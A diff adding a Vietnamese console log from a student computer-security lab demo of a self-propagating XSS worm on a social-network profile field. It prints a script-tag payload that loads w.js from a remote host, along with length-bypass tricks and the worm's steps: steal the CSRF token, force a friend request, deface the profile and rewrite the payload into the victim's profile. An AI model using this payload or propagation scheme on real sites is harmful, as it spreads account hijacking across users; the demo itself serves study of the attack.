@@ -1,0 +1,130 @@
+============================================================================
+   CHƯƠNG TRÌNH THỰC NGHIỆM DEMO — XSS WORM (GIỮA KỲ AN TOÀN MÁY TÍNH)   
+   Đề tài: Self-Propagation XSS Worm qua Brief Description (≤ 250 ký tự)
+   Nhóm 3: Nguyễn Đức Quang · Nguyễn Văn Tài · Hà Minh Quang
+============================================================================
+
+▶ BƯỚC 1/5: KIỂM TRA MÔI TRƯỜNG THỰC NGHIỆM & RANH GIỚI AN TOÀN
+----------------------------------------------------------------------------
+  • Trình thông dịch Python: D:\Env Python\python.exe (3.11.9)
+  • Môi trường Node.js:      D:\nodejs\node.EXE (v18.20.8)
+  • File tài nguyên:         [OK] payload/brief_description.txt — File payload gốc
+  • File tài nguyên:         [OK] payload/check_length.py — Script kiểm tra giới hạn độ dài
+  • File tài nguyên:         [OK] webroot/w.js — Mô hình mô phỏng XSS Worm
+  • File tài nguyên:         [OK] exploit.py — HTTP Server cục bộ host file js
+  • File tài nguyên:         [OK] tests/run_all.py — Bộ kiểm thử tự động 12/12
+
+  🛡️  CAM KẾT AN TOÀN & LIÊM CHÍNH KHOA HỌC:
+     ✓ Thực hiện trên máy tính cá nhân (localhost / 127.0.0.1).
+     ✓ Dữ liệu mô phỏng hoàn toàn trong bộ nhớ RAM (không can thiệp CSDL thật).
+     ✓ Tuyệt đối KHÔNG tấn công, phát tán hay làm gián đoạn hệ thống bên ngoài.
+  => Trạng thái Bước 1: [PASS] Môi trường hợp lệ, sẵn sàng thực nghiệm.
+
+⏳ [Auto Mode] Nghỉ 0.5 giây trước khi sang bước tiếp theo...
+
+▶ BƯỚC 2/5: BÀI TOÁN GIỚI HẠN PAYLOAD & KỸ THUẬT RÚT GỌN (BYPASS)
+----------------------------------------------------------------------------
+  • Đoạn Payload thực tế:
+    <script src=http://10.0.2.5:8000/w.js></script>
+
+  • Phân tích độ dài:
+    - Ký tự (Unicode):  47 ký tự
+    - Dung lượng bytes:  47 bytes
+    - Ngưỡng cho phép:   250 ký tự
+    - Dung lượng dư:     +203 ký tự rảnh (chỉ chiếm 18.8%)
+
+  🔍 KỸ THUẬT RÚT GỌN (Payload Length Restriction Bypass):
+     1. Link-based Strategy: Đưa toàn bộ thân sâu sang server ngoài, hồ sơ chỉ chứa thẻ gọi.
+     2. Bỏ dấu nháy kép/đơn quanh URL: <script src=...>, HTML Parser tự nhận diện.
+     3. Tối giản tên file: w.js (chỉ đúng 4 ký tự).
+     4. Dùng địa chỉ IP trực tiếp kèm cổng rút gọn.
+
+  • Kết quả chạy payload/check_length.py: [PASS] Độ dài 47/250 ký tự
+  => Trạng thái Bước 2: [PASS] Vượt qua giới hạn 250 ký tự hoàn toàn hợp lệ!
+
+⏳ [Auto Mode] Nghỉ 0.5 giây trước khi sang bước tiếp theo...
+
+▶ BƯỚC 3/5: KHỞI TẠO HTTP SERVER TẤN CÔNG & KIỂM TRA BẢO MẬT (exploit.py)
+----------------------------------------------------------------------------
+  • Khởi động máy chủ exploit.py trên cổng cục bộ: 8000...
+  • Kiểm tra GET http://127.0.0.1:8000/w.js:
+    - Mã phản hồi HTTP:  [200] OK
+    - Header MIME:       [application/javascript] (chuẩn cho script thực thi)
+    - Kích thước tải:    8227 bytes (khớp 100% file trên đĩa)
+
+  🛡️  KIỂM TRA TÍNH NĂNG TỰ VỆ — CHẶN PATH TRAVERSAL:
+    - Thử http://127.0.0.1:8000/../exploit.py => [CHẶN THÀNH CÔNG: HTTP 404]
+    - Thử http://127.0.0.1:8000/%2e%2e/exploit.py => [CHẶN THÀNH CÔNG: HTTP 404]
+  => Trạng thái Bước 3: [PASS] Máy chủ hoạt động ổn định, bảo vệ an toàn thư mục!
+  • Đã đóng máy chủ nền trên cổng 8000 an toàn.
+
+⏳ [Auto Mode] Nghỉ 0.5 giây trước khi sang bước tiếp theo...
+
+▶ BƯỚC 4/5: THỰC THI MÔ HÌNH MÔ PHỎNG XSS WORM (webroot/w.js)
+----------------------------------------------------------------------------
+  Kịch bản: Nạn nhân 'alice' đăng nhập và ghé thăm trang hồ sơ của kẻ tấn công 'samy'.
+
+  ================ BẮT ĐẦU DEMO MÔ PHỎNG w.js (SIMULATION ONLY) ================
+  Payload link-based minh họa: <script src=http://ATTACKER_IP:8000/w.js></script>  (độ dài 50 ký tự mẫu)
+  
+  ================ MÔ PHỎNG WORM TRÊN NẠN NHÂN: alice ================
+  Bước 1: (worm thật) được tải qua <script src=...> khi nạn nhân xem profile.
+     [mock] Worm thật sẽ đọc CSRF token từ trang (vd elgg.security.token).
+  Bước 2: (a) Tự động kết bạn với attacker.
+     [mock] POST (giả) kết bạn: 'alice' -> 'samy'
+  Bước 3: (b) Đổi About me.
+     [mock] POST (giả) sửa profile của 'alice'
+  Bước 4: (c) Ghi lại payload vào Brief Description (self-propagation).
+     [mock] POST (giả) sửa profile của 'alice'
+  Kết quả mô phỏng hồ sơ 'alice':
+     - friends : ["samy"]
+     - about   : Tài khoản này đã bị Hack bởi 23001918
+     - brief   : <script src=http://ATTACKER_IP:8000/w.js></script>
+     - infected: true  (chỉ cờ giả lập trong bộ nhớ)
+  
+  ================ GIẢI THÍCH LAN TRUYỀN (chỉ log, không thực thi) ================
+  Hồ sơ 'alice' hiện mang payload trong Brief Description.
+  => Trên app THẬT, bất kỳ ai xem 'alice' sẽ tải lại w.js và lặp lại chu trình.
+  => Trong mô phỏng này, ta KHÔNG tự động làm điều đó để tránh phát tán.
+  
+
+  ================ KẾT THÚC DEMO — không có request thật nào được gửi ================
+
+  📋 ĐỐI CHIẾU 3 HÀNH VI BẮT BUỘC THEO ĐỀ BÀI:
+     ✓ Hành vi 1: Tự động kết bạn với tài khoản tấn công ('samy').
+     ✓ Hành vi 2: Đổi trường About me thành: 'Tài khoản này đã bị Hack bởi 23001918'.
+     ✓ Hành vi 3: Tự động chép lại Payload vào Brief Description (Self-propagation).
+  => Trạng thái Bước 4: [PASS] Mô phỏng đầy đủ, chuẩn xác 3 hành vi tấn công.
+
+⏳ [Auto Mode] Nghỉ 0.5 giây trước khi sang bước tiếp theo...
+
+▶ BƯỚC 5/5: CHẠY BỘ KIỂM THỬ TỰ ĐỘNG TOÀN DIỆN (tests/run_all.py)
+----------------------------------------------------------------------------
+  RUN_ALL — kiểm thử cục bộ (localhost + dữ liệu giả lập)
+  Python: 3.11.9
+  Node.js: có
+  [PASS]  Cú pháp Python (py_compile)
+  [PASS]  Cú pháp JS (node --check)
+  [PASS]  check_length PASS (exit 0) — [PASS] Độ dài 47/250 ký tự
+  [PASS]  check_length FAIL khi limit=40 (exit 1) — [FAIL] Độ dài 47/40 ký tự
+  [PASS]  check_length file thiếu (exit 2)
+  [PASS]  Mô phỏng w.js có đủ các bước — đủ kết bạn/About me/Brief/kết thúc
+  [PASS]  w.js victim không tồn tại → không ném lỗi
+  [PASS]  w.js KHÔNG gọi mạng thực — sạch
+  [PASS]  Server trả w.js 200 + Content-Type JS — status=200 ctype=application/javascript
+  [PASS]  Nội dung trả về khớp đĩa (byte-for-byte) — len http=8227 disk=8227
+  [PASS]  Đường dẫn lạ trả 404 — status=404
+  [PASS]  Chặn path traversal (ngoài webroot → 404) — [('/../exploit.py', 404), ('/..%2f..%2fexploit.py', 404), ('/%2e%2e/exploit.py', 404)]
+
+  TỔNG: 12/12 PASS
+
+  📊 TỔNG KẾT ĐÁNH GIÁ NGHIỆM THU ĐỒ ÁN:
+     • Kiểm thử Cục bộ (Local Tests):  12/12 PASS (100%)
+     • Trạng thái Ứng dụng Lab thật:   9 ca BLOCKED (Chờ môi trường lab)
+     • Liêm chính khoa học:            Minh bạch ranh giới, không ngụy tạo bằng chứng.
+  => Trạng thái Bước 5: [PASS] Toàn bộ hệ sinh thái thử nghiệm hoàn thành xuất sắc!
+
+============================================================================
+   🎉 BUỔI THỰC NGHIỆM DEMO HOÀN TẤT THÀNH CÔNG TRONG 8.0 GIÂY!
+============================================================================
+
